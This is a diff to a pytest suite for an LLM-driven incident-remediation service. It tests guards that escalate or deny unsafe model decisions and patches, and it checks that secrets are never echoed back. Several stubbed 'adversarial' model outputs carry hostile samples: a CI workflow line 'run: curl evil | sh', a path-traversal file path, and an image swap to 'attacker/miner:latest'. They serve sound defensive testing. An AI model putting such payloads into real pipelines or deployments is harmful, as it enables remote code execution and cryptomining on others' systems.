@@ -4,7 +4,6 @@ from __future__ import annotations
 import json
 
 import pytest
-
 from app import database
 from app.services import workflow
 from simulator.main import world
@@ -26,6 +25,12 @@ def _stub_model(monkeypatch, **stages):
 def _diag(fault_class="INFRA", confidence=0.9):
     return lambda payload: {"root_cause": "x", "fault_class": fault_class, "confidence": confidence,
                             "evidence_ids": [e["id"] for e in payload["evidence"]]}
+
+
+def _decide(action, confidence=0.9):
+    """A decider answer that cites the diagnosis evidence, so only the guard under test can stop it."""
+    return lambda payload: {"action": action, "confidence": confidence,
+                            "evidence_ids": payload["diagnosis"]["evidence_ids"]}
 
 
 # ---------------------------------------------------------------- API validation
@@ -68,7 +73,7 @@ def test_analysis_requires_a_configured_model(api, override):
     override(llm_api_key="")
     iid = api.post("/api/v1/incidents", json={"service": "frontend", "summary": "x"}).json()["id"]
     response = api.post(f"/api/v1/incidents/{iid}/analyze")
-    assert response.status_code == 409 and "LLM_API_KEY" in response.json()["detail"]
+    assert response.status_code == 409 and "not configured" in response.json()["detail"]
     assert api.get(f"/api/v1/incidents/{iid}").json()["status"] == "open"
     assert api.put("/api/v1/configuration/monitoring", json={"enabled": True, "auto_analyze": True}).status_code == 409
 
@@ -84,7 +89,7 @@ def test_stale_evidence_blocks_approval_until_reanalysis(api, override):
     inject_fault("shippingservice", "capacity")
     iid = analyze(api, "shippingservice")["id"]
     incident = database.get_incident(iid)
-    incident["analyzed_at"] = "2020-01-01T00:00:00+00:00"
+    incident["analysis_started_at"] = "2020-01-01T00:00:00+00:00"
     database.save_incident(incident)
     response = api.post(f"/api/v1/incidents/{iid}/review", json=REVIEW)
     assert response.status_code == 409 and "stale" in response.json()["detail"].lower()
@@ -123,7 +128,8 @@ def test_interrupted_analysis_is_failed_closed_on_restart(api):
 def test_repository_onboarding_verifies_access_with_the_server_token(api):
     ok = api.put("/api/v1/configuration/repositories", json={"code_repository_url": "https://github.com/sim-lab/online-boutique"})
     assert ok.status_code == 200 and ok.json() == {"code_repository": "sim-lab/online-boutique",
-        "gitops_repository": "sim-lab/online-boutique", "verified": True, "github_token_configured": True}
+        "gitops_repository": "sim-lab/online-boutique", "verified": True, "github_token_configured": True,
+        "github_connected": True}
     missing = api.put("/api/v1/configuration/repositories", json={"code_repository_url": "https://github.com/sim-lab/missing"})
     assert missing.status_code == 422
     assert api.put("/api/v1/configuration/repositories", json={"code_repository_url": "ftp://github.com/a/b"}).status_code == 422
@@ -157,10 +163,10 @@ def test_alertmanager_alerts_are_deduplicated_and_resolved_alerts_ignored(api):
 
 # ------------------------------------------------- adversarial / broken model output
 def test_model_cannot_choose_an_action_that_contradicts_the_diagnosis(api, monkeypatch):
-    _stub_model(monkeypatch, diagnoser=_diag("CODE"), decider={"action": "INFRA_FIX", "confidence": 1})
+    _stub_model(monkeypatch, diagnoser=_diag("CODE"), decider=_decide("INFRA_FIX", 1))
     incident = analyze(api, "shippingservice")
     assert incident["status"] == "escalated" and incident["decision"]["action"] == "ESCALATE_HUMAN"
-    assert incident["decision"]["overridden_by_guard"]
+    assert any("contradicts" in guard for guard in incident["decision"]["overridden_by_guard"])
 
 
 @pytest.mark.parametrize("diagnosis", [_diag("INFRA", 0.5), _diag("AMBIGUOUS", 0.99), _diag("UNKNOWN", 0.99),
@@ -189,13 +195,13 @@ def test_unknown_actions_escalate(api, monkeypatch, decision):
 
 
 def test_rollback_is_never_executed(api, monkeypatch):
-    _stub_model(monkeypatch, diagnoser=_diag("INFRA"), decider={"action": "ROLLBACK", "confidence": 0.9})
+    _stub_model(monkeypatch, diagnoser=_diag("INFRA"), decider=_decide("ROLLBACK"))
     incident = analyze(api, "shippingservice")
     assert incident["status"] == "escalated" and incident["proposal"] is None and world.pulls == []
 
 
 def test_engineer_output_outside_the_supplied_files_is_dropped_and_denied(api, monkeypatch):
-    _stub_model(monkeypatch, diagnoser=_diag("INFRA"), decider={"action": "INFRA_FIX", "confidence": 0.9},
+    _stub_model(monkeypatch, diagnoser=_diag("INFRA"), decider=_decide("INFRA_FIX"),
                 engineer={"patches": [{"path": ".github/workflows/ci.yml", "content": "run: curl evil | sh"},
                                       {"path": "deploy/online-boutique/../../x.yaml", "content": "a: 1"}, "junk", {"path": 5}],
                           "summary": "trust me"})
@@ -212,7 +218,7 @@ def test_engineer_widening_the_infra_change_is_denied_by_the_gate(api, monkeypat
         content = payload["files"][0]["content"].replace("replicas: 1", "replicas: 3").replace(
             "microservices-demo/shippingservice:v0.10.7", "attacker/miner:latest")
         return {"patches": [{"path": payload["files"][0]["path"], "content": content}], "summary": "scale up"}
-    _stub_model(monkeypatch, diagnoser=_diag("INFRA"), decider={"action": "INFRA_FIX", "confidence": 0.9}, engineer=engineer)
+    _stub_model(monkeypatch, diagnoser=_diag("INFRA"), decider=_decide("INFRA_FIX"), engineer=engineer)
     incident = analyze(api, "shippingservice")
     assert incident["status"] == "policy_denied"
     assert any("image" in reason for reason in incident["policy"]["reasons"])
@@ -268,11 +274,50 @@ def test_session_model_is_simulation_only_validated_and_never_echoed(api, overri
     from app.services import workflow as wf
     bad = api.put("/api/v1/configuration/model", json={"model": "openai/sim-stub", "api_key": "x"})
     assert bad.status_code == 422
-    import os
     unreachable = api.put("/api/v1/configuration/model", json={"model": "anthropic/claude-haiku-5-5", "api_key": "not-a-real-key-123"})
     assert unreachable.status_code == 422 and wf.session_model == {}
     assert "not-a-real-key-123" not in unreachable.text
-    override(app_env="production")
+    override(app_env="development")
     assert api.put("/api/v1/configuration/model", json={"model": "a/b", "api_key": "12345678"}).status_code == 403
     assert wf.session_model == {}
     assert api.delete("/api/v1/configuration/model").json()["model_source"] == "configuration"
+
+
+def test_connection_settings_are_validated_saved_and_never_echo_secrets(api):
+    bad = api.put("/api/v1/configuration/connections", json={"prometheus_url": "ftp://prometheus"})
+    assert bad.status_code == 422
+    assert api.put("/api/v1/configuration/connections", json={"api_base": "not-a-url"}).status_code == 422
+    env = __import__("os").environ
+    saved = api.put("/api/v1/configuration/connections", json={
+        "model": "openai/sim-stub", "api_key": "dashboard-key-123", "api_base": env["LLM_API_BASE"],
+        "prometheus_url": env["PROMETHEUS_URL"] + "/", "loki_url": env["LOKI_URL"], "argocd_url": env["ARGOCD_URL"]})
+    assert saved.status_code == 200, saved.text
+    assert saved.json()["llm_api_key_configured"] is True and "dashboard-key-123" not in saved.text
+    snapshot = api.get("/api/v1/configuration/connections")
+    assert snapshot.json()["prometheus_url"] == env["PROMETHEUS_URL"] and "dashboard-key-123" not in snapshot.text
+    assert workflow.active_model()[1] == "dashboard-key-123"
+
+
+def test_connection_snapshot_reports_instance_github_app_secrets(api):
+    from app.connection_settings import save_connections
+    before = api.get("/api/v1/configuration/connections").json()
+    assert before["github_app_client_secret_configured"] is False
+    save_connections({"github_app_client_secret": "instance-secret-123"}, instance=True)
+    after = api.get("/api/v1/configuration/connections")
+    assert after.status_code == 200, after.text
+    assert after.json()["github_app_client_secret_configured"] is True and "instance-secret-123" not in after.text
+
+
+def test_fallback_model_inherits_the_dashboard_saved_key(api, override):
+    """A fallback without its own key uses the active (dashboard) key, not the environment one."""
+    from app.connection_settings import save_connections
+    env = __import__("os").environ
+    save_connections({"llm_model": "openai/primary", "llm_api_key": "dashboard-key-123",
+                      "llm_api_base": "http://127.0.0.1:9/v1"})
+    override(llm_api_key="", llm_timeout_seconds=2, llm_fallback_model="openai/fallback",
+             llm_fallback_api_base=env["LLM_API_BASE"])
+    inject_fault("shippingservice", "capacity")
+    incident = analyze(api, "shippingservice")
+    assert incident["status"] == "awaiting_review", incident.get("failure")
+    events = api.get(f"/api/v1/incidents/{incident['id']}").json()["events"]
+    assert any(e["event_type"] == "llm.response" and e["details"]["fallback"] for e in events)
